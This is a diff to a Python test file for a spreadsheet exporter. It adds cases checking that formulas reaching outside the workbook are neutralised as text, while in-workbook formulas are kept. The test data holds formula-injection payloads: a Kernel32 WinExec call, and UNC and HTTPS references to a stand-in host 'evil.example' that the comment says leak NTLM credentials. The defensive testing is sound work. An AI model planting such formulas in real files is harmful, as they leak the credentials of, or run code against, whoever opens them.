@@ -30,6 +30,15 @@ def _export(rows: list[list[str | float | int | None]]):
         '=CALL("Kernel32","WinExec","JCJ","calc",0)',
         '=RTD("server",,"topic")',
         "  =WEBSERVICE(A1)",
+        # External workbook references: Excel resolves them when the file opens, and a
+        # UNC path sends the opener's NTLM credentials to that host.
+        r"='\\evil.example\s\[x.xlsx]S'!A1",
+        "='https://evil.example/[x.xlsx]S'!A1",
+        "=[x.xlsx]Sheet1!A1",
+        "=[1]Sheet1!A1",
+        r"=SUM('C:\Users\x\[book.xlsx]S'!A1:A3)",
+        r"='\\evil.example\share\S'!A1",
+        "='file:///etc/S'!A1",
     ],
 )
 def test_a_formula_that_reaches_outside_is_exported_as_text(formula: str) -> None:
@@ -48,6 +57,8 @@ def test_a_formula_that_reaches_outside_is_exported_as_text(formula: str) -> Non
         '=IF(A1>0,"up","down")',
         '=CONCAT("a|b",A1)',
         "=VLOOKUP(A1,Data!A:B,2,0)",
+        "='P&L'!B4",
+        '="[draft] "&A1',
     ],
 )
 def test_a_formula_within_the_workbook_stays_a_formula(formula: str) -> None:
